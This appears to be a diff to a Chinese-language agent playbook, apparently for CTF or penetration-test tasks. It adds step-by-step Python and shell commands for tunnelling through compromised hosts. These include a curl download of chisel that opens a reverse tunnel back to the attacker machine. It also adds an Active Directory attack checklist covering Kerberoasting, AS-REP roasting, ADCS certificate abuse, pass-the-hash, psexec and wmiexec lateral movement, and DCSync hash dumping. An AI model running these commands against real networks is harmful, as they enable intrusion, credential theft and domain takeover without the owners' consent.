@@ -33,6 +33,167 @@
 - 记录每跳的凭据/密钥和端口映射，方便后续复现。
 - 使用 `toolset.terminal` 管理多个会话，每跳一个独立 session。
 
+---
+
+## 多层内网穿透标准流程
+
+### 流程概览
+```
+入口机 shell → 内网探测 → 建立 SOCKS 代理 → proxychains 扫描第二层 → 下一跳
+```
+
+### 方式 A：SSH 动态端口转发（最优先）
+```python
+import toolset, time
+t = toolset.terminal
+
+sid = t.new_session()
+# 1. SSH 动态端口转发（在入口机上建 SOCKS5 代理）
+t.send_keys(sid, "ssh -D 1080 -N -f user@<入口机IP>", enter=True)
+time.sleep(3)
+
+# 2. 配置 proxychains
+t.send_keys(sid, "echo 'socks5 127.0.0.1 1080' >> /etc/proxychains4.conf", enter=True)
+
+# 3. 通过代理扫描第二层内网
+t.send_keys(sid, "proxychains4 nmap -sT -Pn -p 22,80,445,3389 10.0.1.0/24", enter=True)
+time.sleep(30)
+print(t.get_output(sid))
+```
+
+### 方式 B：chisel 隧道（无 SSH 时用）
+```python
+import toolset, time
+t = toolset.terminal
+
+# Session 1: 沙箱端启动 chisel server
+sid_server = t.new_session()
+t.send_keys(sid_server, "chisel server --reverse --port 9999", enter=True)
+time.sleep(2)
+
+# Session 2: 在入口机上运行 chisel client（需已获得 RCE）
+sid_target = t.new_session()
+# 假设已通过 webshell/RCE 在入口机执行：
+t.send_keys(sid_target, """
+curl -fSL https://github.com/jpillora/chisel/releases/download/v1.10.1/chisel_1.10.1_linux_amd64.gz -o /tmp/chisel.gz
+gunzip /tmp/chisel.gz && chmod +x /tmp/chisel
+/tmp/chisel client <沙箱IP>:9999 R:socks
+""", enter=True)
+time.sleep(5)
+
+# Session 3: 沙箱端通过 SOCKS 代理扫描内网
+sid_scan = t.new_session()
+t.send_keys(sid_scan, "proxychains4 nmap -sT -Pn 10.0.1.0/24 -p 22,80,445,3389", enter=True)
+time.sleep(30)
+print(t.get_output(sid_scan))
+```
+
+### 方式 C：多层串联（三层及以上）
+```
+沙箱 ←chisel/ssh→ 入口机 ←chisel/ssh→ 内网机1 ←chisel/ssh→ 内网机2
+     SOCKS:1080        SOCKS:1081            SOCKS:1082
+```
+配置 proxychains 链：
+```
+# /etc/proxychains4.conf
+strict_chain
+[ProxyList]
+socks5 127.0.0.1 1080
+socks5 127.0.0.1 1081
+```
+
+### socat 端口转发（特定服务访问）
+```python
+# 把内网 MySQL 映射到本地
+t.send_keys(sid, "socat TCP-LISTEN:33306,fork TCP:<内网IP>:3306 &", enter=True)
+# 然后直接连接 localhost:33306
+t.send_keys(sid, "mysql -h 127.0.0.1 -P 33306 -u root -p", enter=True)
+```
+
+---
+
+## 域渗透攻击 Checklist
+
+### 阶段 1：枚举
+```python
+import toolset, time
+t = toolset.terminal
+sid = t.new_session()
+
+# 1a. BloodHound 数据采集
+t.send_keys(sid, "bloodhound-python -d corp.local -u 'user' -p 'pass' -ns <DC_IP> -c All", enter=True)
+time.sleep(30)
+print(t.get_output(sid))
+
+# 1b. LDAP 枚举用户和组
+r = toolset.pentest.ad.ldap_search(
+    target="<DC_IP>", base_dn="DC=corp,DC=local",
+    bind_dn="user@corp.local", password="pass",
+    query_filter="(&(objectClass=user)(!(userAccountControl:1.2.840.113556.1.4.803:=2)))",
+    attributes="cn,memberOf,servicePrincipalName",
+)
+print(r)
+
+# 1c. SPN 扫描（发现 Kerberoastable 账户）
+t.send_keys(sid, "impacket-GetUserSPNs corp.local/user:pass -dc-ip <DC_IP>", enter=True)
+time.sleep(10)
+print(t.get_output(sid))
+
+# 1d. SMB 共享枚举
+r = toolset.pentest.ad.smb_enum(
+    target="<DC_IP>", username="user", password="pass", domain="corp.local",
+)
+print(r)
+```
+
+### 阶段 2：凭据获取与提权
+```python
+# 2a. Kerberoasting（离线破解服务票据）
+t.send_keys(sid, "impacket-GetUserSPNs corp.local/user:pass -dc-ip <DC_IP> -request -outputfile kerberoast.txt", enter=True)
+time.sleep(10)
+t.send_keys(sid, "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt", enter=True)
+
+# 2b. AS-REP Roasting（无需预认证的账户）
+t.send_keys(sid, "impacket-GetNPUsers corp.local/ -dc-ip <DC_IP> -usersfile users.txt -format hashcat -outputfile asrep.txt", enter=True)
+
+# 2c. ADCS 证书攻击（ESC1）
+t.send_keys(sid, "certipy find -u user@corp.local -p pass -dc-ip <DC_IP>", enter=True)
+time.sleep(15)
+# 若发现 ESC1：
+t.send_keys(sid, "certipy req -u user@corp.local -p pass -dc-ip <DC_IP> -ca 'CA-NAME' -template 'VulnTemplate' -upn administrator@corp.local", enter=True)
+```
+
+### 阶段 3：横移
+```python
+# 3a. Pass-the-Hash
+t.send_keys(sid, "impacket-psexec corp.local/admin@<TARGET_IP> -hashes aad3b435b51404eeaad3b435b51404ee:<NTLM_HASH>", enter=True)
+
+# 3b. Pass-the-Ticket
+t.send_keys(sid, "export KRB5CCNAME=admin.ccache", enter=True)
+t.send_keys(sid, "impacket-psexec corp.local/admin@<TARGET_IP> -k -no-pass", enter=True)
+
+# 3c. WMI 横移
+t.send_keys(sid, "impacket-wmiexec corp.local/admin:pass@<TARGET_IP>", enter=True)
+
+# 3d. netexec 批量检测
+t.send_keys(sid, "netexec smb 10.0.0.0/24 -u admin -p pass -d corp.local", enter=True)
+time.sleep(20)
+print(t.get_output(sid))
+```
+
+### 阶段 4：域控制器获取
+```python
+# 4a. DCSync（提取所有哈希）
+t.send_keys(sid, "impacket-secretsdump corp.local/admin:pass@<DC_IP>", enter=True)
+time.sleep(30)
+print(t.get_output(sid))
+
+# 4b. 域控 flag 提取
+t.send_keys(sid, "impacket-psexec corp.local/administrator@<DC_IP> -hashes <HASH> 'type C:\\flag.txt'", enter=True)
+```
+
+---
+
 ## 可用工具
 - `mcp__sandbox__execute_code`
 
